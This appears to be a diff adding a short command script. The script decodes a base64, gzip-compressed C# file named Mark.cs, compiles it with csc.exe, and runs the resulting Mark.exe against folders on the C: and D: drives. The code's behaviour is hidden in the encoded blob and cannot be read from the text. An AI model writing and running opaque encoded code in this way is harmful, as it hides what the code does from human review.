@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 500
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\Mark.cs') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICOAWN2sCA01hcmsuY3MAtVbdUxs3EH/PX6HqAXTj43KmecjkODoESIYWSCamzQPhQb5b26plyUg6f47/9650Z2M7IWU602HgpNVqP3772xWVFapPOnPrYJSRamuXnGspoXBCK5t8BAVGFHsaF4L3lbZOFHbv5OrTnuAOZm5fNDDASxRkr6zjaIQUkltLPpPlK0Ia0YUIEXAzP7HOoHIsteqfkg4es1pCJtHyWT2dK5g+d8qijHw2ugD0+pg3qwRNG8f8tUYSBFeqpxnt2coJSWNcCBTUUQYACG1hHH9a6AxAyssZFJWDvMelhfgLlMIglGhIldyUnyo3rlzuTAUrDKFJw+WPya5G8gUButOXqvSRPiZfuXAftLmcCecFPY0AFoM1DJIIRVzSGUs8PvymDqOILFHmSJHL5EqVMPvUY4fvDvGqT5/MMiJ6rDhNDw78Prkz88/cWGAy6VTd2iorWu0IT8SIRbGuHJmhVX2/rZHGxVrjIUebK2LAVUYRjeunSk60KMmlj9eH5Aax/6j4LFTmBDenZBrV8SokS37Uzsg1YntS8+QU8fE12RZ5EOplKBHp67wECX3uYOnRCZ5ExkR+pRwYqYshlIhEYWAEyjEDveArik5UFpEpE2hwlT1dzdNMnLhBJlotDK12RWYhjnrD+hqvzBrO4NIlZ2XJZlG22pRnfS2UJ0Ll37VQXncfnA6fr2s5HXAX7+C05vp3gD3HfJ6HHpmgo47T4yl3xYDYfLOuY76FqQ8l1AV9qXiKu1JXXQlkZHObXEo+tojanXZc3ggphYVCqxI7/jnP3W3PXv6+ErIE0zTjjuwHPB56oLrJHzC3kSfoL0McRcpxoSyj7+cOLI0ODvhGiIpsiJLu/fDhiOOfU/X6OEWWJmfjMWDvUOzNYcv/ZWyjFL1mdZqRQvbqOihG0yRNaYRBoXWrJSRfjXBwLRQwukzjozdvVmTZfufV0hUi9NouHFker2gcSoYCFesf1PYGI20SvH8gHOvWZFvm/D59yGre52/SNCNdzBGV7IhLGRALgl/Th5iMwPEnUfttur5qcTxziXxFv2RDYN5HtygM35Pj+otc3kBeU8wDjkbvH5Zv4/Yq2i/I5OmcjivTh+RvqxUOwTH+LhaLert1r6u1JCV3/Omin3VxmIYrP5U2I69s0W/fhliZOgGMzfPKD0tt5sk52nOw2TMX1fmRvRZVTYc2ZiF33ixtfaxEmSDF/Zdtl/mW/tQP7Jze6AkwiINNoC0/JBoPfpeRD2LNkzMpA0EZ+FNsE4djJukKBCtUM3peGQUjGvv6/kTJHzfgN5qrBo+XPF5jPQVj/fOEdTu61ajRQ0fk6FyPRvjukODx6C8tqxGcYyHx6MKICVyDw/GJ/VMiVZ955FbR/vNUz72kIwHGrI39simeH3S0WEwxsjnB52roH88W84z5jZIFcQZsITh9R8m4sm5OoxaNUccNsIunCY3DpCp33qDjKF7P/poYSIfw7wbzYGLdgY9IL/TOk4BtqljzZRL7sxtdQkMJ5E4QnRUB3QBQEHQG3EByqxXE7SiMKR89tkCtw0K547Que3INqu8GvlwbDPDGJM+3++ngIJhY1vCgSmmqvsBhjOKhntZI/V+5P9L/mvqLMyabxCpbKQGFAFIskFhQDF6c1t5o6m2Npp12o1utQuveoo9+RoXWukCzaHSv+r1/DVf7kY7rviYCQ/EPWPXi0H/iebIzb/Z16rA2rf69Yuynq9fwP6/+AW4S2FTTCwAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\Mark.cs'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\Mark.cs').Length
+XX
+ps <<XX
+cd C:\rs
+& C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /nologo /platform:x64 /out:Mark.exe Mark.cs
+.\Mark.exe C:\rs\mm
+'--- D:'
+.\Mark.exe D:\mm
+XX
